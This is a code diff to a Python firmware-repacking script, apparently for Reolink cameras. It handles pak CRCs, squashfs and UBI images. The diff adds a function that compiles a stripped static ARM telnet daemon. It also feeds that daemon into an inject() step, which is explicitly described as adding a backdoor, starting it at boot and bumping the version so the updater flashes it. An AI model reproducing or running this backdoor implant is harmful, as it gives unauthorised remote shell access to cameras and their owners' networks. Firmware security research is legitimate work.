@@ -18,7 +18,8 @@ The pak CRC scheme (validated against the stock pak):
   crc32_raw = standard reflected CRC-32 with init 0 and no final inversion.
 
 Baichuan framing/crypto ported from starkillerOG/reolink_aio (MIT).
-Needs: mksquashfs, unsquashfs, ubinize (mtd-utils).
+Needs: mksquashfs, unsquashfs, ubinize (mtd-utils), and an ARM cross-compiler
+(arm-linux-gnueabihf-gcc, or set CC) to build the ttd payload from ttd.c.
 """
 import hashlib
 import json
@@ -144,9 +145,18 @@ def squashfs_to_ubi(sq, out):
     subprocess.run(["ubinize", "-o", out, "-m", "2048", "-p", str(PEB), ini], check=True)
 
 
+def build_ttd():
+    """Compile the static ARM telnetd from ttd.c."""
+    ttd = os.path.join(HERE, "ttd")
+    subprocess.run([os.environ.get("CC", "arm-linux-gnueabihf-gcc"),
+                    "-nostdlib", "-static", "-Os", "-s", "-fno-ident",
+                    "-Wl,--build-id=none", "-o", ttd, os.path.join(HERE, "ttd.c")], check=True)
+    return ttd
+
+
 def inject(tree):
     """Add the backdoor, start it at boot, bump the version so the updater flashes."""
-    shutil.copy(os.path.join(HERE, "ttd"), os.path.join(tree, "ttd"))
+    shutil.copy(build_ttd(), os.path.join(tree, "ttd"))
     os.chmod(os.path.join(tree, "ttd"), 0o755)
 
     boot = os.path.join(tree, "vg_boot.sh")
